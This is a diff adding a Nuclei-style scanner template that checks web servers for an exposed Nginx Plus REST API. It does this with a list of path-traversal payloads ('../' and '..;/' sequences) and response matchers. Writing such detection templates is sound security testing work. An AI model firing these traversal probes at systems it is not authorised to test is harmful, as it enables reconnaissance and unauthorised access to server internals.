@@ -1,0 +1,107 @@
+id: nginx-api-traversal
+name: Nginx Plus Rest API - Traversal
+author: encodedguy
+severity: high
+description: Access to Nginx Plus Rest API was discovered.
+tags:
+- nginx
+- fuzz
+- misconfig
+- lfi
+- vuln
+- nuclei
+references:
+- https://nginx.org/en/docs/http/ngx_http_api_module.html
+- https://x.com/akshaysharma71/status/1825815869953552844
+info:
+  cwe-id: CWE-23
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /{{paths}}
+  attack: batteringram
+  payloads:
+    paths:
+    - api/1/nginx
+    - api/2/nginx
+    - api/3/nginx
+    - api/5/nginx
+    - api/9/nginx
+    - ../../../../../../api/1/nginx
+    - ../../../../../../api/2/nginx
+    - ../../../../../../api/3/nginx
+    - ../../../../../../api/5/nginx
+    - ../../../../../../api/9/nginx
+    - ../../../../../api/1/nginx
+    - ../../../../../api/2/nginx
+    - ../../../../../api/3/nginx
+    - ../../../../../api/5/nginx
+    - ../../../../../api/9/nginx
+    - ../../../../api/1/nginx
+    - ../../../../api/2/nginx
+    - ../../../../api/3/nginx
+    - ../../../../api/5/nginx
+    - ../../../../api/9/nginx
+    - ../../../api/1/nginx
+    - ../../../api/2/nginx
+    - ../../../api/3/nginx
+    - ../../../api/5/nginx
+    - ../../../api/9/nginx
+    - ../../api/1/nginx
+    - ../../api/2/nginx
+    - ../../api/3/nginx
+    - ../../api/5/nginx
+    - ../../api/9/nginx
+    - ../api/1/nginx
+    - ../api/2/nginx
+    - ../api/3/nginx
+    - ../api/5/nginx
+    - ../api/9/nginx
+    - ..;/..;/..;/..;/..;/..;/api/1/nginx
+    - ..;/..;/..;/..;/..;/..;/api/2/nginx
+    - ..;/..;/..;/..;/..;/..;/api/3/nginx
+    - ..;/..;/..;/..;/..;/..;/api/5/nginx
+    - ..;/..;/..;/..;/..;/..;/api/9/nginx
+    - ..;/..;/..;/..;/..;/api/1/nginx
+    - ..;/..;/..;/..;/..;/api/2/nginx
+    - ..;/..;/..;/..;/..;/api/3/nginx
+    - ..;/..;/..;/..;/..;/api/5/nginx
+    - ..;/..;/..;/..;/..;/api/9/nginx
+    - ..;/..;/..;/..;/api/1/nginx
+    - ..;/..;/..;/..;/api/2/nginx
+    - ..;/..;/..;/..;/api/3/nginx
+    - ..;/..;/..;/..;/api/5/nginx
+    - ..;/..;/..;/..;/api/9/nginx
+    - ..;/..;/..;/api/1/nginx
+    - ..;/..;/..;/api/2/nginx
+    - ..;/..;/..;/api/3/nginx
+    - ..;/..;/..;/api/5/nginx
+    - ..;/..;/..;/api/9/nginx
+    - ..;/..;/api/1/nginx
+    - ..;/..;/api/2/nginx
+    - ..;/..;/api/3/nginx
+    - ..;/..;/api/5/nginx
+    - ..;/..;/api/9/nginx
+    - ..;/api/1/nginx
+    - ..;/api/2/nginx
+    - ..;/api/3/nginx
+    - ..;/api/5/nginx
+    - ..;/api/9/nginx
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - version
+    - build
+    - address
+    - load_timestamp
+  - type: dsl
+    dsl:
+    - contains(content_type, "application/json")
+  - type: status
+    status:
+    - 200
